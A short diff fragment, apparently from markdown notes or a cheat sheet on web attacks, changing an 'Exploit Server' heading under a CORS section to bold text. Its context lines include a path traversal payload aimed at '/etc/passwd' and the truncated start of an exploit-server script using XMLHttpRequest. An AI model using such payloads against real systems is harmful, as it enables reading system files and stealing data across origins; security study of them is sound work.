@@ -6,7 +6,7 @@
 `../../../etc/passwd`
 
 ## CORS
-# Exploit Server
+**Exploit Server**
 ```js
 <script>
         const request = new XMLHttpRequest();
